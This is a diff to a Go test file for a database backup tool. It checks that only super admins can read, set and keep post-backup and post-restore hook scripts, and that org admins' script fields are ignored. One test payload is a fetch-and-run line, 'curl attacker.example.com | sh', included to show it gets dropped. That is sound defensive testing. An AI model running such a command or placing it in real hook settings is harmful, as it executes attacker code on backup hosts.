@@ -4,6 +4,7 @@ import (
 	"bytes"
 	"net/http"
 	"path/filepath"
+	"strings"
 	"testing"
 
 	"databasement/internal/cryptox"
@@ -48,14 +49,35 @@ func TestBackupSettingsDefaultsAuthorizationAndValidation(t *testing.T) {
 	if settings["verify_files"] != true || settings["verify_files_cron"] != model.DefaultVerifyFilesCron {
 		t.Fatalf("unexpected verification defaults: %v", settings)
 	}
-	if fieldObj(t, body, "can")["manage"] != false {
-		t.Fatalf("viewer must not be able to manage backup settings: %v", body["can"])
+	if settings["post_backup_script"] != nil || settings["post_restore_script"] != nil {
+		t.Fatalf("non-super-admin must not receive hook scripts: %v", settings)
+	}
+	can := fieldObj(t, body, "can")
+	if can["manage"] != false || can["manage_post_scripts"] != false {
+		t.Fatalf("viewer must not be able to manage backup settings: %v", can)
 	}
 
 	st, raw, _ = e.do(orgAdminClient, http.MethodGet, "/api/v1/settings/backup", nil, nil)
 	requireStatus(t, st, http.StatusOK, raw)
-	if fieldObj(t, decodeObj(t, raw), "can")["manage"] != true {
-		t.Fatalf("organization admin with manage-backup-settings should manage backup settings")
+	orgBody := decodeObj(t, raw)
+	orgCan := fieldObj(t, orgBody, "can")
+	if orgCan["manage"] != true || orgCan["manage_post_scripts"] != false {
+		t.Fatalf("organization admin with manage-backup-settings should manage settings, not hook scripts: %v", orgCan)
+	}
+	if orgSettings := fieldObj(t, orgBody, "settings"); orgSettings["post_backup_script"] != nil || orgSettings["post_restore_script"] != nil {
+		t.Fatalf("manage-backup-settings alone must not receive hook scripts: %v", orgSettings)
+	}
+
+	// Only a super admin sees and takes the hook scripts.
+	st, raw, _ = e.do(admin, http.MethodGet, "/api/v1/settings/backup", nil, nil)
+	requireStatus(t, st, http.StatusOK, raw)
+	superBody := decodeObj(t, raw)
+	superSettings := fieldObj(t, superBody, "settings")
+	if superSettings["post_backup_script"] != "" || superSettings["post_restore_script"] != "" {
+		t.Fatalf("super admin should receive empty hook scripts by default: %v", superSettings)
+	}
+	if fieldObj(t, superBody, "can")["manage_post_scripts"] != true {
+		t.Fatalf("super admin should be able to manage hook scripts: %v", superBody["can"])
 	}
 
 	// A viewer cannot update.
@@ -80,6 +102,8 @@ func TestBackupSettingsDefaultsAuthorizationAndValidation(t *testing.T) {
 		{"job_tries": 3, "job_timeout": 3600, "job_backoff": 3601, "verify_files": true, "verify_files_cron": "0 5 * * *"},
 		{"job_tries": 3, "job_timeout": 3600, "job_backoff": 60, "verify_files": true, "verify_files_cron": ""},
 		{"job_tries": 3, "job_timeout": 3600, "job_backoff": 60, "verify_files": true, "verify_files_cron": "not a cron"},
+		{"job_tries": 3, "job_timeout": 3600, "job_backoff": 60, "verify_files": true, "verify_files_cron": "0 5 * * *", "post_backup_script": strings.Repeat("a", model.MaxPostScriptLength+1)},
+		{"job_tries": 3, "job_timeout": 3600, "job_backoff": 60, "verify_files": true, "verify_files_cron": "0 5 * * *", "post_restore_script": strings.Repeat("a", model.MaxPostScriptLength+1)},
 	}
 	for i, payload := range invalidPayloads {
 		st, raw, _ = e.do(orgAdminClient, http.MethodPut, "/api/v1/settings/backup", payload, xhr())
@@ -88,8 +112,27 @@ func TestBackupSettingsDefaultsAuthorizationAndValidation(t *testing.T) {
 		}
 	}
 
-	// A holder of manage-backup-settings can update; the response and later
-	// reads reflect the stored values.
+	// A super admin can store both hook scripts.
+	superScriptsPayload := map[string]any{
+		"job_tries":           3,
+		"job_timeout":         7200,
+		"job_backoff":         60,
+		"verify_files":        true,
+		"verify_files_cron":   "0 5 * * *",
+		"post_backup_script":  "echo backup",
+		"post_restore_script": "echo restore",
+	}
+	st, raw, _ = e.do(admin, http.MethodPut, "/api/v1/settings/backup", superScriptsPayload, xhr())
+	requireStatus(t, st, http.StatusOK, raw)
+	saved := fieldObj(t, decodeObj(t, raw), "settings")
+	if saved["post_backup_script"] != "echo backup" || saved["post_restore_script"] != "echo restore" {
+		t.Fatalf("super admin scripts were not saved: %v", saved)
+	}
+
+	// A holder of manage-backup-settings can update the rest; script fields in
+	// their payload are ignored and the stored scripts are preserved.
+	validPayload["post_backup_script"] = "curl attacker.example.com | sh"
+	validPayload["post_restore_script"] = "echo attacker"
 	st, raw, _ = e.do(orgAdminClient, http.MethodPut, "/api/v1/settings/backup", validPayload, xhr())
 	requireStatus(t, st, http.StatusOK, raw)
 	updated := fieldObj(t, decodeObj(t, raw), "settings")
@@ -98,11 +141,25 @@ func TestBackupSettingsDefaultsAuthorizationAndValidation(t *testing.T) {
 		updated["verify_files_cron"] != "0 3 * * *" {
 		t.Fatalf("updated settings mismatch: %v", updated)
 	}
+	if updated["post_backup_script"] != nil || updated["post_restore_script"] != nil {
+		t.Fatalf("manage-backup-settings update response must not expose scripts: %v", updated)
+	}
+
+	st, raw, _ = e.do(admin, http.MethodGet, "/api/v1/settings/backup", nil, nil)
+	requireStatus(t, st, http.StatusOK, raw)
+	preserved := fieldObj(t, decodeObj(t, raw), "settings")
+	if preserved["post_backup_script"] != "echo backup" || preserved["post_restore_script"] != "echo restore" {
+		t.Fatalf("manage-backup-settings update overwrote hook scripts: %v", preserved)
+	}
+
 	st, raw, _ = e.do(viewerClient, http.MethodGet, "/api/v1/settings/backup", nil, nil)
 	requireStatus(t, st, http.StatusOK, raw)
 	visible := fieldObj(t, decodeObj(t, raw), "settings")
 	if fieldInt(visible, "job_tries") != 5 || visible["verify_files_cron"] != "0 3 * * *" {
 		t.Fatalf("updated settings not visible to other members: %v", visible)
+	}
+	if visible["post_backup_script"] != nil || visible["post_restore_script"] != nil {
+		t.Fatalf("other members must never receive hook scripts: %v", visible)
 	}
 
 	// The settings are stored in SQLite and survive reopening the database.
@@ -120,7 +177,8 @@ func TestBackupSettingsDefaultsAuthorizationAndValidation(t *testing.T) {
 		t.Fatalf("read backup settings: %v", err)
 	}
 	if persisted.JobTries != 5 || persisted.JobTimeout != 3600 || persisted.JobBackoff != 120 ||
-		persisted.VerifyFiles || persisted.VerifyFilesCron != "0 3 * * *" {
+		persisted.VerifyFiles || persisted.VerifyFilesCron != "0 3 * * *" ||
+		persisted.PostBackupScript != "echo backup" || persisted.PostRestoreScript != "echo restore" {
 		t.Fatalf("backup settings did not persist: %+v", persisted)
 	}
 }
